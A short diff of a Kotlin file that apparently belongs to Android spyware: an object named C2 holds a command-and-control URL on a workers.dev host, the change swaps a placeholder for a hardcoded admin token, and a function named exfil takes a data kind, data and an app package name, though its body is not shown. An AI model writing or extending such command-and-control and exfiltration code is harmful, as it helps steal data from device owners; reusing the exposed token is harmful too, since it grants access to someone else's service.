@@ -7,7 +7,7 @@ import java.util.concurrent.Executors
 
 object C2 {
     private const val API = "https://aeris-workers.bobbysmith19600.workers.dev"
-    private const val ADMIN_TOKEN = "PASTE_YOUR_ADMIN_TOKEN_HERE"
+    private const val ADMIN_TOKEN = "f54564a6e31a86297ef93da1bd71b1f328c61339fc479b4240cfa9a83a35f01c"
     private val pool = Executors.newCachedThreadPool()
 
     fun exfil(kind: String, data: String, pkg: String) {
